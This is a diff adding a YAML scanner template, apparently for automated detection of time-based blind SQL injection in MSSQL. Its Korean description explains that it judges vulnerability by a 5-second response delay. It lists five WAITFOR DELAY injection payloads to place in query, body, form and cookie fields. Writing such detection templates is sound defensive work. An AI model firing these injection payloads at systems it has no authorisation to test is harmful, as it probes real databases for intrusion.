@@ -1,0 +1,25 @@
+id: sqli-mssql-time-blind
+
+info:
+  name: 'MSSQL Time-Based Blind SQL Injection (WAITFOR DELAY)'
+  severity: 'high'
+  description: |
+    MSSQL WAITFOR DELAY 명령을 이용한 시간 지연으로 블라인드 SQLi 탐지.
+    에러 없이 5초 응답 지연만으로 취약 여부 판단.
+
+definition:
+  method: ['GET', 'POST']
+  position: ['query', 'body', 'form_field', 'cookie']
+
+payloads:
+  - "'; WAITFOR DELAY '0:0:5'--"
+  - "1; WAITFOR DELAY '0:0:5'--"
+  - "' AND 1=1; WAITFOR DELAY '0:0:5'--"
+  - "'; IF (1=1) WAITFOR DELAY '0:0:5'--"
+  - "1' WAITFOR DELAY '0:0:5'--"
+
+matchers-condition: or
+
+matchers:
+  - type: time
+    delay: 5
